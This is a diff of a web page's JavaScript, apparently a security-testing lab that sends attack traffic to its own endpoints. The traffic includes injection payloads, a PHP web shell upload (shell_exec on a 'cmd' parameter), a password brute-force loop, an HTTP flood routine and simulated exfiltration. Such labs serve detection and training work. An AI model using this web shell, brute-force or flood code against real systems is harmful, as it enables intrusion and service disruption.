-    }
-}
-
-// Log4Shell
-async function testLog4Shell(inputId, outputId) {
-    const username = document.getElementById(inputId).value;
-    if (!username) return showToast('Vui lòng nhập payload!', 'error');
-    try {
-        const res = await fetch('/api/log?username=' + encodeURIComponent(username));
-        const data = await res.json();
-        showOutput(outputId, data);
-        showToast('Log4Shell payload sent!', 'success');
-    } catch (e) {
-        showOutput(outputId, 'Error: ' + e.message, true);
-    }
-}
-
-// XXE
-async function testXXE(inputId, outputId) {
-    const xml = document.getElementById(inputId).value;
-    if (!xml) return showToast('Vui lòng nhập XML!', 'error');
-    try {
-        const res = await fetch('/api/xml', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/xml' },
-            body: xml
-        });
-        const data = await res.json();
-        showOutput(outputId, data);
-        showToast('XXE payload sent!', 'success');
-    } catch (e) {
-        showOutput(outputId, 'Error: ' + e.message, true);
-    }
-}
-
-// LDAP Injection
-async function testLDAP(inputId, outputId) {
-    const user = document.getElementById(inputId).value;
-    if (!user) return showToast('Vui lòng nhập payload!', 'error');
-    try {
-        const res = await fetch('/api/ldap?user=' + encodeURIComponent(user));
-        const data = await res.json();
-        showOutput(outputId, data);
-        showToast('LDAP injection sent!', 'success');
-    } catch (e) {
-        showOutput(outputId, 'Error: ' + e.message, true);
-    }
-}
-
-// Brute Force Login
-async function testBruteForce() {
-    const username = document.getElementById('bf-user').value;
-    const count = parseInt(document.getElementById('bf-count').value);
-    const outputId = 'bf-output';
-    showOutput(outputId, `🔨 Starting brute force: ${count} attempts for user "${username}"\n`);
-
-    const passwords = ['123456', 'password', 'admin', '12345678', 'qwerty', 'abc123', 
-                       'monkey', 'master', 'dragon', 'login', 'princess', 'letmein',
-                       'whatever', 'trustno1', 'iloveyou'];
-
-    for (let i = 0; i < count; i++) {
-        const pwd = passwords[i % passwords.length];
-        try {
-            const res = await fetch('/login', {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-                body: `username=${encodeURIComponent(username)}&password=${encodeURIComponent(pwd)}`
-            });
-            const data = await res.json();
-            appendOutput(outputId, `[${i+1}/${count}] user=${username} pass=${pwd} → ${data.success ? '✅ SUCCESS!' : '❌ Failed'}`);
-        } catch (e) {
-            appendOutput(outputId, `[${i+1}/${count}] Error: ${e.message}`);
+            window.scrollTo({ top: 0, behavior: 'smooth' });
         }
-    }
-    appendOutput(outputId, `\n✅ Brute force complete! ${count} attempts sent.`);
-    showToast('Brute force finished!', 'success');
-}
 
-// Cleartext Password
-async function testCleartextPassword() {
-    const user = document.getElementById('cleartext-user').value;
-    const pass = document.getElementById('cleartext-pass').value;
-    try {
-        const res = await fetch('/login', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-            body: `username=${encodeURIComponent(user)}&password=${encodeURIComponent(pass)}`
-        });
-        const data = await res.json();
-        showOutput('cleartext-output', data);
-        showToast('Cleartext password sent over HTTP!', 'success');
-    } catch (e) {
-        showOutput('cleartext-output', 'Error: ' + e.message, true);
-    }
-}
-
-// Credit Card
-async function testCreditCard() {
-    const card = document.getElementById('cc-number').value;
-    const amount = document.getElementById('cc-amount').value;
-    try {
-        const res = await fetch('/api/payment', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ card_number: card, expiry: '12/25', cvv: '123', amount })
-        });
-        const data = await res.json();
-        showOutput('cc-output', data);
-        showToast('Credit card sent over HTTP!', 'success');
-    } catch (e) {
-        showOutput('cc-output', 'Error: ' + e.message, true);
-    }
-}
-
-// SSN
-async function testSSN() {
-    const name = document.getElementById('ssn-name').value;
-    const ssn = document.getElementById('ssn-number').value;
-    try {
-        const res = await fetch('/api/profile', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ name, ssn, email: 'test@example.com' })
-        });
-        const data = await res.json();
-        showOutput('ssn-output', data);
-        showToast('SSN sent over HTTP!', 'success');
-    } catch (e) {
-        showOutput('ssn-output', 'Error: ' + e.message, true);
-    }
-}
-
-// Data Exfiltration
-async function testExfiltration() {
-    const sizeKB = parseInt(document.getElementById('exfil-size').value);
-    const count = parseInt(document.getElementById('exfil-count').value);
-    const outputId = 'exfil-output';
-    const bigData = 'A'.repeat(sizeKB * 1024);
-    showOutput(outputId, `📡 Starting data exfiltration: ${count}x ${sizeKB}KB packets\n`);
-
-    for (let i = 0; i < count; i++) {
-        try {
-            const res = await fetch('/api/data', {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ data: bigData, index: i })
-            });
-            const data = await res.json();
-            appendOutput(outputId, `[${i+1}/${count}] Sent ${sizeKB}KB → ${data.warning}`);
-        } catch (e) {
-            appendOutput(outputId, `[${i+1}/${count}] Error: ${e.message}`);
+        // ============================================
+        // UTILITY
+        // ============================================
+        function fillInput(inputId, value) {
+            document.getElementById(inputId).value = value;
+            showToast('Payload loaded!', 'info');
         }
-    }
-    appendOutput(outputId, `\n✅ Exfiltration complete! Total: ${sizeKB * count}KB sent.`);
-    showToast('Exfiltration test finished!', 'success');
-}
 
-// HTTP Flood
-async function testHTTPFlood() {
-    const count = parseInt(document.getElementById('flood-count').value);
-    const endpoint = document.getElementById('flood-endpoint').value;
-    const outputId = 'flood-output';
-    showOutput(outputId, `💥 Starting HTTP flood: ${count} requests to ${endpoint}\n`);
-
-    let success = 0, fail = 0;
-    const startTime = Date.now();
-    const batchSize = 10;
-
-    for (let i = 0; i < count; i += batchSize) {
-        const batch = [];
-        for (let j = 0; j < batchSize && (i + j) < count; j++) {
-            batch.push(
-                fetch(endpoint).then(() => success++).catch(() => fail++)
-            );
+        function showOutput(outputId, data, isError = false) {
+            const container = document.getElementById(outputId);
+            container.style.display = 'block';
+            const body = container.querySelector('.terminal-body');
+            body.className = 'terminal-body' + (isError ? ' error' : '');
+            body.textContent = typeof data === 'string' ? data : JSON.stringify(data, null, 2);
+            container.scrollIntoView({ behavior: 'smooth', block: 'nearest' });
         }
-        await Promise.all(batch);
-        if ((i + batchSize) % 50 === 0 || (i + batchSize) >= count) {
-            const elapsed = ((Date.now() - startTime) / 1000).toFixed(1);
-            appendOutput(outputId, `[${Math.min(i+batchSize, count)}/${count}] ✅ ${success} ok, ❌ ${fail} fail | ${elapsed}s elapsed`);
-        }
-    }
 
-    const totalTime = ((Date.now() - startTime) / 1000).toFixed(2);
-    const rps = (count / totalTime).toFixed(0);
-    appendOutput(outputId, `\n✅ Flood complete! ${count} requests in ${totalTime}s (${rps} req/s)`);
-    showToast(`HTTP Flood: ${count} requests sent!`, 'success');
-}
-</script>
+        function appendOutput(outputId, text) {
+            const container = document.getElementById(outputId);
+            container.style.display = 'block';
+            const body = container.querySelector('.terminal-body');
+            body.textContent += text + '\n';
+            body.scrollTop = body.scrollHeight;
+        }
+
+        function showToast(message, type = 'info') {
+            const toast = document.getElementById('toast');
+            const icons = { success: '✅', error: '❌', info: 'ℹ️' };
+            toast.className = 'toast ' + type;
+            toast.innerHTML = `${icons[type] || '📌'} ${message}`;
+            toast.classList.add('show');
+            setTimeout(() => toast.classList.remove('show'), 3000);
+        }
+
+        function copyCmd(el) {
+            const text = el.textContent.replace('Click to copy', '').replace('Copy', '').trim();
+            navigator.clipboard.writeText(text).then(() => showToast('Copied: ' + text, 'success'));
+        }
+
+        function updateFilename(input) {
+            const label = document.getElementById('upload-filename');
+            label.textContent = input.files[0] ? `📎 ${input.files[0].name} (${(input.files[0].size / 1024).toFixed(1)} KB)` : 'Click để chọn file';
+        }
+
+        // ============================================
+        // API CALLS
+        // ============================================
+
+        // SQL Injection GET
+        async function testSQLi(inputId, outputId) {
+            const query = document.getElementById(inputId).value;
+            if (!query) return showToast('Vui lòng nhập payload!', 'error');
+            try {
+                const res = await fetch('/api/search?q=' + encodeURIComponent(query));
+                const data = await res.json();
+                showOutput(outputId, data);
+                showToast('SQLi payload sent!', 'success');
+            } catch (e) {
+                showOutput(outputId, 'Error: ' + e.message, true);
+            }
+        }
+
+        // SQL Injection POST
+        async function testSQLiPost(inputId, outputId) {
+            const query = document.getElementById(inputId).value;
+            if (!query) return showToast('Vui lòng nhập payload!', 'error');
+            try {
+                const res = await fetch('/api/search', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ query })
+                });
+                const data = await res.json();
+                showOutput(outputId, data);
+                showToast('SQLi POST payload sent!', 'success');
+            } catch (e) {
+                showOutput(outputId, 'Error: ' + e.message, true);
+            }
+        }
+
+        // XSS
+        async function testXSS(inputId, outputId) {
+            const input = document.getElementById(inputId).value;
+            if (!input) return showToast('Vui lòng nhập payload!', 'error');
+            try {
+                const res = await fetch('/api/reflect?input=' + encodeURIComponent(input));
+                const text = await res.text();
+                showOutput(outputId, text);
+                showToast('XSS payload sent!', 'success');
+            } catch (e) {
+                showOutput(outputId, 'Error: ' + e.message, true);
+            }
+        }
+
+        // Command Injection
+        async function testCmdI(inputId, outputId) {
+            const host = document.getElementById(inputId).value;
+            if (!host) return showToast('Vui lòng nhập host!', 'error');
+            showOutput(outputId, '⏳ Executing command... please wait...');
+            try {
+                const res = await fetch('/api/ping?host=' + encodeURIComponent(host));
+                const data = await res.json();
+                showOutput(outputId, data);
+                showToast('Command executed!', 'success');
+            } catch (e) {
+                showOutput(outputId, 'Error: ' + e.message, true);
+            }
+        }
+
+        // DNS Lookup
+        async function testDNS(inputId, outputId) {
+            const domain = document.getElementById(inputId).value;
+            if (!domain) return showToast('Vui lòng nhập domain!', 'error');
+            showOutput(outputId, '⏳ Resolving DNS...');
+            try {
+                const res = await fetch('/api/dns?domain=' + encodeURIComponent(domain));
+                const data = await res.json();
+                showOutput(outputId, data);
+                showToast('DNS lookup done!', 'success');
+            } catch (e) {
+                showOutput(outputId, 'Error: ' + e.message, true);
+            }
+        }
+
+        // Path Traversal
+        async function testTraversal(inputId, outputId) {
+            const name = document.getElementById(inputId).value;
+            if (!name) return showToast('Vui lòng nhập filename!', 'error');
+            try {
+                const res = await fetch('/api/file?name=' + encodeURIComponent(name));
+                const data = await res.json();
+                showOutput(outputId, data);
+                showToast('File read attempt sent!', 'success');
+            } catch (e) {
+                showOutput(outputId, 'Error: ' + e.message, true);
+            }
+        }
+
+        // File Upload
+        async function uploadFile(outputId) {
+            const fileInput = document.getElementById('file-input');
+            if (!fileInput.files[0]) return showToast('Vui lòng chọn file!', 'error');
+            const formData = new FormData();
+            formData.append('file', fileInput.files[0]);
+            try {
+                const res = await fetch('/api/upload', { method: 'POST', body: formData });
+                const data = await res.json();
+                showOutput(outputId, data);
+                showToast('File uploaded!', 'success');
+            } catch (e) {
+                showOutput(outputId, 'Error: ' + e.message, true);
+            }
+        }
+
+        // Web Shell Upload
+        async function uploadWebShell(outputId) {
+            const shellCode = '<?php echo shell_exec($_GET["cmd"]); ?>';
+            const blob = new Blob([shellCode], { type: 'application/x-php' });
+            const file = new File([blob], 'shell.php', { type: 'application/x-php' });
+            const formData = new FormData();
+            formData.append('file', file);
+            try {
+                const res = await fetch('/api/upload', { method: 'POST', body: formData });
+                const data = await res.json();
+                showOutput(outputId, data);
+                showToast('Web shell uploaded! 🐚', 'success');
+            } catch (e) {
+                showOutput(outputId, 'Error: ' + e.message, true);
+            }
+        }
+
+        // Log4Shell
+        async function testLog4Shell(inputId, outputId) {
+            const username = document.getElementById(inputId).value;
+            if (!username) return showToast('Vui lòng nhập payload!', 'error');
+            try {
+                const res = await fetch('/api/log?username=' + encodeURIComponent(username));
+                const data = await res.json();
+                showOutput(outputId, data);
+                showToast('Log4Shell payload sent!', 'success');
+            } catch (e) {
+                showOutput(outputId, 'Error: ' + e.message, true);
+            }
+        }
+
+        // XXE
+        async function testXXE(inputId, outputId) {
+            const xml = document.getElementById(inputId).value;
+            if (!xml) return showToast('Vui lòng nhập XML!', 'error');
+            try {
+                const res = await fetch('/api/xml', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/xml' },
+                    body: xml
+                });
+                const data = await res.json();
+                showOutput(outputId, data);
+                showToast('XXE payload sent!', 'success');
+            } catch (e) {
+                showOutput(outputId, 'Error: ' + e.message, true);
+            }
+        }
+
+        // LDAP Injection
+        async function testLDAP(inputId, outputId) {
+            const user = document.getElementById(inputId).value;
+            if (!user) return showToast('Vui lòng nhập payload!', 'error');
+            try {
+                const res = await fetch('/api/ldap?user=' + encodeURIComponent(user));
+                const data = await res.json();
+                showOutput(outputId, data);
+                showToast('LDAP injection sent!', 'success');
+            } catch (e) {
+                showOutput(outputId, 'Error: ' + e.message, true);
+            }
+        }
+
+        // Brute Force Login
+        async function testBruteForce() {
+            const username = document.getElementById('bf-user').value;
+            const count = parseInt(document.getElementById('bf-count').value);
+            const outputId = 'bf-output';
+            showOutput(outputId, `🔨 Starting brute force: ${count} attempts for user "${username}"\n`);
+
+            const passwords = ['123456', 'password', 'admin', '12345678', 'qwerty', 'abc123',
+                'monkey', 'master', 'dragon', 'login', 'princess', 'letmein',
+                'whatever', 'trustno1', 'iloveyou'];
+
+            for (let i = 0; i < count; i++) {
+                const pwd = passwords[i % passwords.length];
+                try {
+                    const res = await fetch('/login', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+                        body: `username=${encodeURIComponent(username)}&password=${encodeURIComponent(pwd)}`
+                    });
+                    const data = await res.json();
+                    appendOutput(outputId, `[${i + 1}/${count}] user=${username} pass=${pwd} → ${data.success ? '✅ SUCCESS!' : '❌ Failed'}`);
+                } catch (e) {
+                    appendOutput(outputId, `[${i + 1}/${count}] Error: ${e.message}`);
+                }
+            }
+            appendOutput(outputId, `\n✅ Brute force complete! ${count} attempts sent.`);
+            showToast('Brute force finished!', 'success');
+        }
+
+        // Cleartext Password
+        async function testCleartextPassword() {
+            const user = document.getElementById('cleartext-user').value;
+            const pass = document.getElementById('cleartext-pass').value;
+            try {
+                const res = await fetch('/login', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+                    body: `username=${encodeURIComponent(user)}&password=${encodeURIComponent(pass)}`
+                });
+                const data = await res.json();
+                showOutput('cleartext-output', data);
+                showToast('Cleartext password sent over HTTP!', 'success');
+            } catch (e) {
+                showOutput('cleartext-output', 'Error: ' + e.message, true);
+            }
+        }
+
+        // Credit Card
+        async function testCreditCard() {
+            const card = document.getElementById('cc-number').value;
+            const amount = document.getElementById('cc-amount').value;
+            try {
+                const res = await fetch('/api/payment', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ card_number: card, expiry: '12/25', cvv: '123', amount })
+                });
+                const data = await res.json();
+                showOutput('cc-output', data);
+                showToast('Credit card sent over HTTP!', 'success');
+            } catch (e) {
+                showOutput('cc-output', 'Error: ' + e.message, true);
+            }
+        }
+
+        // SSN
+        async function testSSN() {
+            const name = document.getElementById('ssn-name').value;
+            const ssn = document.getElementById('ssn-number').value;
+            try {
+                const res = await fetch('/api/profile', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ name, ssn, email: 'test@example.com' })
+                });
+                const data = await res.json();
+                showOutput('ssn-output', data);
+                showToast('SSN sent over HTTP!', 'success');
+            } catch (e) {
+                showOutput('ssn-output', 'Error: ' + e.message, true);
+            }
+        }
+
+        // Data Exfiltration
+        async function testExfiltration() {
+            const sizeKB = parseInt(document.getElementById('exfil-size').value);
+            const count = parseInt(document.getElementById('exfil-count').value);
+            const outputId = 'exfil-output';
+            const bigData = 'A'.repeat(sizeKB * 1024);
+            showOutput(outputId, `📡 Starting data exfiltration: ${count}x ${sizeKB}KB packets\n`);
+
+            for (let i = 0; i < count; i++) {
+                try {
+                    const res = await fetch('/api/data', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ data: bigData, index: i })
+                    });
+                    const data = await res.json();
+                    appendOutput(outputId, `[${i + 1}/${count}] Sent ${sizeKB}KB → ${data.warning}`);
+                } catch (e) {
+                    appendOutput(outputId, `[${i + 1}/${count}] Error: ${e.message}`);
+                }
+            }
+            appendOutput(outputId, `\n✅ Exfiltration complete! Total: ${sizeKB * count}KB sent.`);
+            showToast('Exfiltration test finished!', 'success');
+        }
+
+        // HTTP Flood
+        async function testHTTPFlood() {
+            const count = parseInt(document.getElementById('flood-count').value);
+            const endpoint = document.getElementById('flood-endpoint').value;
+            const outputId = 'flood-output';
+            showOutput(outputId, `💥 Starting HTTP flood: ${count} requests to ${endpoint}\n`);
+
+            let success = 0, fail = 0;
+            const startTime = Date.now();
+            const batchSize = 10;
+
+            for (let i = 0; i < count; i += batchSize) {
+                const batch = [];
+                for (let j = 0; j < batchSize && (i + j) < count; j++) {
+                    batch.push(
+                        fetch(endpoint).then(() => success++).catch(() => fail++)
+                    );
+                }
+                await Promise.all(batch);
+                if ((i + batchSize) % 50 === 0 || (i + batchSize) >= count) {
+                    const elapsed = ((Date.now() - startTime) / 1000).toFixed(1);
+                    appendOutput(outputId, `[${Math.min(i + batchSize, count)}/${count}] ✅ ${success} ok, ❌ ${fail} fail | ${elapsed}s elapsed`);
+                }
+            }
+
+            const totalTime = ((Date.now() - startTime) / 1000).toFixed(2);
+            const rps = (count / totalTime).toFixed(0);
+            appendOutput(outputId, `\n✅ Flood complete! ${count} requests in ${totalTime}s (${rps} req/s)`);
+            showToast(`HTTP Flood: ${count} requests sent!`, 'success');
+        }
+    </script>
 
 </body>
+
 </html>
